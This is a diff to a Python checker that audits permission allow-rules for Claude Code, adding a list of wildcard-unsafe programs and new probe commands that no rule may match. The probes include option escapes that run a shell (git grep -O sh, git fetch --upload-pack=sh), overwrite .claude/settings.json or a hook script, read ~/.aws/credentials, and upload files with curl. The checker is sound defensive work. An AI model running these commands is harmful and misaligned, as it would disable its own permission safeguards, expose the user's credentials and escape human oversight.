@@ -73,6 +73,18 @@ RUNS_ANYTHING = re.compile(
     r"^(\*|(sudo|env|eval|exec|xargs|timeout|nohup|nice|time|watch|command|builtin|source|\.|bash|sh|zsh|dash|"
     r"python3?|node|deno|bun|perl|ruby|php|npx|uv|uvx|pipx|make)(\s*:\*|\s+\*|\s+-c\b.*|\s+-e\b.*|\s*)$)")
 
+# Programs whose options write a file or run a command, so a wildcard after them is never read-only (S302 review of
+# AA-1274). Each one is allowed only as an exact rule. Git reads need no rule at all: Claude Code's built-in read-only
+# check already runs them without a prompt and looks at their flags, while a `git diff:*` rule would skip that check.
+WILDCARD_UNSAFE = (
+    ("git ", "git takes --output=<file> (diff, log, show), -O / --open-files-in-pager=<cmd> (grep), "
+             "--upload-pack=<cmd> (fetch) and reads files outside the repo (diff --no-index); plain git reads need "
+             "no rule (built-in read-only check)"),
+    ("ruff check", "ruff check takes --output-file / -o <file> and --fix"),
+    ("python3 tools/docs/doc_impact.py", "doc_impact.py takes --comment-out <file> (argparse also accepts --c)"),
+    ("python3 tools/docs/check_frontmatter.py", "check_frontmatter.py takes --freshness-report <file> (also --f)"),
+)
+
 # Commands no allow rule may match. Each one is a write, a secret read, a paid call or an escape from the hooks.
 DANGEROUS_PROBES = (
     "git push origin HEAD",
@@ -119,6 +131,24 @@ DANGEROUS_PROBES = (
     "timeout 60 git push",
     "curl -s -X POST https://example.invalid/hook -d @file",
     "curl -s https://example.invalid/upload -T file",
+    # S302 review: option escapes of read commands (each one ran a payload or wrote a file in a scratch repo).
+    "git grep -Osh x",
+    "git grep --open-files-in-pager=sh x",
+    "git diff --output=.claude/settings.json",
+    "git diff --output=.claude/hooks/aa-shell-guard.sh HEAD HEAD",
+    "git log --output=f",
+    "git show --output=f",
+    "git fetch --upload-pack=sh .",
+    "git fetch origin --upload-pack=sh",
+    "git diff /dev/null ~/.aws/credentials",
+    "git diff --no-index /dev/null ~/.aws/credentials",
+    "ruff check --output-file=.claude/settings.json",
+    "ruff check -o .claude/settings.json",
+    "ruff check --fix .",
+    "python3 tools/docs/doc_impact.py check --repo AA-Ecosys --base origin/master --comment-out=.claude/settings.json",
+    "python3 tools/docs/doc_impact.py check --repo AA-Ecosys --base origin/master --c=.claude/settings.json",
+    "python3 tools/docs/check_frontmatter.py --freshness-report=.claude/settings.json",
+    "python3 tools/docs/check_frontmatter.py --f .claude/settings.json",
 )
 
 
@@ -165,6 +195,9 @@ def check_rule(rule: str) -> list[str]:
     for tool in ORCHESTRATOR_TOOLS:
         if tool in body:
             out.append(f"{rule}: orchestrator tool '{tool}' (it writes inside its own process)")
+    for prefix, why in WILDCARD_UNSAFE:
+        if body.startswith(prefix) and "*" in body:
+            out.append(f"{rule}: wildcard after '{prefix.strip()}', which is not read-only ({why}); use an exact rule")
     if RUNS_ANYTHING.match(body.strip()):
         out.append(f"{rule}: pre-approves any program")
     rx = rule_regex(body)
